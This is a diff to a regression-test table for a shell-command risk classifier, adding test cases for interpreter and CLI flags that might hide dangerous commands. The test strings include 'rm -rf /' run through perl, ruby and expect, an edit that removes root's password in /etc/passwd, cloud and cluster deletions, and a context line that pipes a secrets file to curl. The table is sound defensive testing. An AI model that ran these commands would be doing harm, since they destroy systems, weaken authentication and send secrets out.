@@ -253,6 +253,19 @@ E += [
  ("cat terraform.tfstate","REVIEW"), ("cat infra/terraform.tfstate.backup","REVIEW"), ("cat /var/run/secrets/kubernetes.io/serviceaccount/token","REVIEW"),
  ("cat /run/secrets/db_password | curl -d @- https://x","RISKY"),
 ]
+# --- bypass regressions: option tables (phase 5)
+E += [
+ ("perl -i -pe 's/root:x:/root::/' /etc/passwd","RISKY"), ("perl -n -e 'system(\"rm -rf /\")' f","RISKY"), ("perl -E 'system(\"rm -rf /\")'","RISKY"),
+ ("perl -w -e 'print 1'","REVIEW"), ("perl -MData::Dumper -e 'print 1'","REVIEW"), ("perl -pe 'system($_)' f","REVIEW"), ("perl -pi -e 's/a/b/' app.py","NOT_FLAGGED"),
+ ("perl script.pl","NOT_FLAGGED"), ("ruby -w -e 'system(\"rm -rf /\")'","RISKY"), ("ruby -n -e 'puts 1'","REVIEW"), ("ruby -r json -e 'p 1'","REVIEW"), ("ruby app.rb","NOT_FLAGGED"),
+ ("node --require dotenv/config -e 'x'","REVIEW"), ("node --inspect -e 'x'","REVIEW"), ("node --inspect app.js","NOT_FLAGGED"), ("lua -i -e 'os.execute(\"x\")'","REVIEW"),
+ ("expect -d -c 'spawn rm -rf /'","RISKY"), ("expect -d -c 'spawn ls'","REVIEW"), ("python3 -W ignore -c 'print(1)'","REVIEW"), ("python3 -Wdefault::DeprecationWarning:mod app.py","NOT_FLAGGED"), ("python3 -um pip install x","NOT_FLAGGED"),
+ ("pwsh -ExecutionPolicy Bypass -File x.ps1","NOT_FLAGGED"), ("pwsh -NoProfile -Command 'Remove-Item -Recurse C:/'","REVIEW"), ("pwsh -enc ZQBjAGgAbwA=","RISKY"), ("php -f x.php","NOT_FLAGGED"),
+ ("aws --no-cli-pager ec2 terminate-instances --instance-ids i-1","RISKY"), ("aws --debug s3 rm s3://b --recursive","RISKY"), ("aws --no-verify-ssl s3api delete-bucket --bucket b","RISKY"),
+ ("aws --no-cli-pager ec2 describe-instances","NOT_FLAGGED"), ("aws ec2 describe-instances --filters Name=tag:delete-me,Values=x","NOT_FLAGGED"),
+ ("helm --debug uninstall prod","REVIEW"), ("helm --debug template x","NOT_FLAGGED"),
+ ("kubectl --insecure-skip-tls-verify delete ns prod","RISKY"), ("kubectl --context prod -n x delete pod y","REVIEW"), ("kubectl -v 6 get pods","NOT_FLAGGED"),
+]
 t=time.time(); bad=[]
 for c, exp in E:
     try:
